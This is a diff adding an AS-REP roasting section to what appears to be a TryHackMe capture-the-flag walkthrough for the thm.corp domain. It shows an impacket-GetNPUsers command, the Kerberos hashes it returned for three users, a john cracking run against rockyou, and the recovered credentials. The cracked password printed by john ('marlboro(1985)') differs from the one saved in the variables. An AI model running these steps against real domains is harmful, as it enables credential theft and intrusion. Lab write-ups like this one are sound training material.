@@ -135,6 +135,51 @@ Mode                LastWriteTime         Length Name
 
 
 ![](assets/Pasted%20image%2020261229174244.png)
+
+**The  Kerbroasting Hash can not be cracked directory, So I need to try As-rep from scratch**
+
+#### As-rep with credentials 
+
+```
+impacket-GetNPUsers  $DOMAIN/$USER:$PASS -dc-ip $IP -request -format john -outputfile asrep_hash.txt
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+Name           MemberOf                                                      PasswordLastSet             LastLogon                   UAC      
+-------------  ------------------------------------------------------------  --------------------------  --------------------------  --------
+ERNESTO_SILVA  CN=Gu-gerardway-distlist1,OU=AWS,OU=Stage,DC=thm,DC=corp      2023-07-19 00:21:44.224354  2026-12-29 17:56:25.882525  0x410200 
+TABATHA_BRITT  CN=Gu-gerardway-distlist1,OU=AWS,OU=Stage,DC=thm,DC=corp      2023-08-22 04:32:59.571306  2026-12-29 17:56:26.288767  0x410200 
+LEANN_LONG     CN=CH-ecu-distlist1,OU=Groups,OU=OGC,OU=Stage,DC=thm,DC=corp  2023-07-19 00:21:44.161807  2026-12-29 17:56:26.757515  0x410200 
+
+
+
+$krb5asrep$ERNESTO_SILVA@THM.CORP:66bc0b7a46221f06b41a0e083e2b4b85$07efaa55fe61a2ae8dd9ae58be626f340673f2190b06190cd191f26636072d424a3ab8be8597c78169e54f0da8406c9f6c9c9a65b855474bcc4cba1a496b034f5357a5ae721bbacbe5f280e51012aa6a6c06924af4d962af6647f01779d0f89d0a92a03c29fd1da3f61a8af3c8546d89d8db1b491714a9672260ca5f530722f397c702fb3fe7aeb5d0d2048c57f6c85d5e9f6cf8fbd7ca7a74bb8e01a23d5c377214e68eef3a226dd4e9e6e43e10a12ca1c08e5b82b877d36cebe711cfe6322371d193d5f26672361f2ff0188ec0274dc9378f8fe414fa1eba4c7b2ce6587e41b0349899
+$krb5asrep$TABATHA_BRITT@THM.CORP:cd5175473cd8ff5020d61f3d3ce8eb72$55c5ae5f0c84086064145a49eaec2456508cc9bf9a0a3994b96f657a437d342c7f845a31d44142672071e43f293dbc5f16251ee1ca73224a206fbf3eabe2c47c8490d7350dcdff8978ded3b1bfb6d0cf1849a29e223eedd9faded0c39a1a45d94341700d11193183aad3a39747080fc4b518efd31f9b6822ad6a825c0bee4db056794ab4e7eb98d3f30413c8d86c71c4f6a399f82e878b4969c80e05d5fbdc8f967aaf13aaf2c3d134b1fa705c2d26a1eef71c7c230faa544ae4c0e0c8480f2593d2ce03eb99444998086a8f3013825414443bc9855cf41ec21fd06fe5a787edd1ca9fb3
+$krb5asrep$LEANN_LONG@THM.CORP:a8f90d70e421cf39b8e088b25a03b280$7c62b8c6dbcdb4f524e4c6701b713c3258480bd245010cb8635b4b5c7370fdbea6f2702abb1d6059d239962b9fbbfa3c59e10e10bdf5a329006fc6cfd9636d590792f59a774fd8ac2fccb2d8abf1c276faec5c1fcd78dda5bf7753300926eed381693279b2bdbed53aeb62a97901cf7a198b221c3c903f56e65506862bcdb6abab44d8b25d13cddcaec969227b0f1f55403d98ad458657444f70757d2d0e6d11c9578841dcfe80cad598446539fc8ab422ac5fabf8ec91e75427f7f2f36e986a519b17f35ddb54120d9346f68cb73cfbcf9d5f9ea51b0f3033b81a469fdd0f323ee82b6b
+
+```
+
+#### Crack the as-rep
+
+```
+john hash_ap_req --wordlist=/usr/share/wordlists/rockyou.txt 
+Using default input encoding: UTF-8
+Loaded 3 password hashes with 3 different salts (krb5asrep, Kerberos 5 AS-REP etype 17/18/23 [MD4 HMAC-MD5 RC4 / PBKDF2 HMAC-SHA1 AES 128/128 ASIMD 4x])
+Will run 5 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+marlboro(1985)   ($krb5asrep$TABATHA_BRITT@THM.CORP)     
+1g 0:00:00:12 DONE (2026-12-29 18:02) 0.08244g/s 1182Kp/s 2844Kc/s 2844KC/s "chinor23"..*7¡Vamos!
+Use the "--show" option to display all of the cracked passwords reliably
+Session completed. 
+
+```
+
+DOMAIN=thm.corp
+IP=10.113.181.188
+USER=TABATHA_BRITT
+PASS=marlboro
+
+
+
 ## Privilege Escalation 
 
 
